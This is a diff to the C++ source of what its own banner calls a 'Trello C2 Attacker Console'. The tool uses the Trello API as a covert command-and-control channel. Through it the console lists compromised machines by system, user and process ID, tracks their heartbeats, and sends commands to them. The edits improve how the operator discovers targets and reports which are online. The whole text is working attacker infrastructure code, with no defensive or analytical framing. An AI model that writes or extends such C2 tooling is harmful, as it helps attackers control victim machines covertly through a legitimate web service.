@@ -256,6 +256,8 @@ void NewMachineRegistrations() {
 }
 
 void DiscoverExistingTargets() {
+    // clear the targets map
+    targets.clear();
     std::string boardPath = "/1/boards/" + BOARD_ID + "/lists";
     std::wstring wBoardPath = BuildPath(boardPath);
     std::string listsJson = HttpGet(L"api.trello.com", wBoardPath.c_str());
@@ -271,6 +273,12 @@ void DiscoverExistingTargets() {
     std::string statusListPath = "/1/lists/" + STATUS_LIST_ID + "/cards?filter=open&fields=name,desc";
     std::wstring wStatusListPath = BuildPath(statusListPath);
     std::string statusCardsJson = HttpGet(L"api.trello.com", wStatusListPath.c_str());
+
+    struct TargetStatus {
+        std::string status;
+        std::string lastHeartbeat;
+    };
+    std::map<std::string, TargetStatus> statusMap;
 
     // Map from target key -> last heartbeat string
     std::map<std::string, std::string> heartbeatMap;
@@ -291,16 +299,20 @@ void DiscoverExistingTargets() {
             }
 
             std::string targetKey = statusCardNames[i];   // already in "sys|user|pid" format
-            if (heartbeatTime == 0 || (now - heartbeatTime) > HEARTBEAT_TIMEOUT) {
-                // Offline (or never seen)
-                // We'll still add them to the map so we can print "Offline", but they won't be offered as interactive.
-                // However, DiscoverExistingTargets currently only keeps targets that have matching status cards.
-                // For offline, we might want to skip them entirely. We'll filter them out.
-                continue;
+
+            TargetStatus ts;
+            if (heartbeatTime == 0) {
+                ts.status = "Offline";
+                ts.lastHeartbeat = "Never";
+            } else if ((now - heartbeatTime) > HEARTBEAT_TIMEOUT) {
+                ts.status = "Offline";
+                ts.lastHeartbeat = FormatUtcTime(heartbeatTime);
+            } else {
+                ts.status = "Online";
+                ts.lastHeartbeat = FormatUtcTime(heartbeatTime);
             }
 
-            // Online: store the formatted time
-            heartbeatMap[targetKey] = FormatUtcTime(heartbeatTime);
+            statusMap[targetKey] = ts;
         }
     }
 
@@ -330,9 +342,9 @@ void DiscoverExistingTargets() {
         std::string pid      = baseName.substr(second + 1);
         std::string targetKey = sysName + "|" + userName + "|" + pid;
 
-        // Only keep targets that have a recent heartbeat
-        auto hbIt = heartbeatMap.find(targetKey);
-        if (hbIt == heartbeatMap.end()) continue;   // offline or never seen
+        auto statusIt = statusMap.find(targetKey);
+        if (statusIt == statusMap.end()) continue;
+
 
         Target t;
         t.systemName = sysName;
@@ -340,12 +352,12 @@ void DiscoverExistingTargets() {
         t.pid        = pid;
         t.cmdListId  = ids[i];
         t.resListId  = resListId;
-        t.activeStatus = "Online";
-        t.lastHeartbeat = hbIt->second;
+        t.activeStatus = statusIt->second.status;
+        t.lastHeartbeat = statusIt->second.lastHeartbeat;
         targets[targetKey] = t;
 
         std::cout << "[*] Active target: " << targetKey
-                  << " (status: Online)"
+                  << " (status: " << t.activeStatus << ")"
                   << " (last heartbeat: " << t.lastHeartbeat << ")\n";
     }
 
@@ -370,21 +382,33 @@ std::string WaitForResult(const std::string& resListId, int timeoutSecs = 30) {
 }
 
 int main() {
-    std::cout << "Trello C2 Attacker Console - Multi-Target\n";
-    std::cout << "Discovering existing targets...\n";
-    NewMachineRegistrations();
-    DiscoverExistingTargets();
+    // std::cout << "Trello C2 Attacker Console - Multi-Target\n";
+    // std::cout << "Discovering existing targets...\n";
+    // NewMachineRegistrations();
+    // DiscoverExistingTargets();
 
-    if (targets.empty()) {
-        std::cout << "[!] No active targets found. Exiting.\n";
-        return 0;
-    }
+    // if (targets.empty()) {
+    //     std::cout << "[!] No active targets found. Exiting.\n";
+    //     return 0;
+    // }
 
     // Main menu: select a target
     while (true) {
         std::cout << "\n--- Available Targets ---\n";
-        targets.clear();
+        NewMachineRegistrations();
+
+        // // Give new targets time to receive list IDs and post their status/heartbeat
+        std::cout << "Waiting for 15 seconds...\n";
+        std::this_thread::sleep_for(std::chrono::seconds(15));
+
+        std::cout << "Discovering existing targets...\n";
         DiscoverExistingTargets();
+
+        if (targets.empty()) {
+            std::cout << "[!] No active targets found. Exiting.\n";
+            return 0;
+        }
+
         int idx = 1;
         std::vector<std::string> keys;   // to map user input to map key
         for (const auto& pair : targets) {
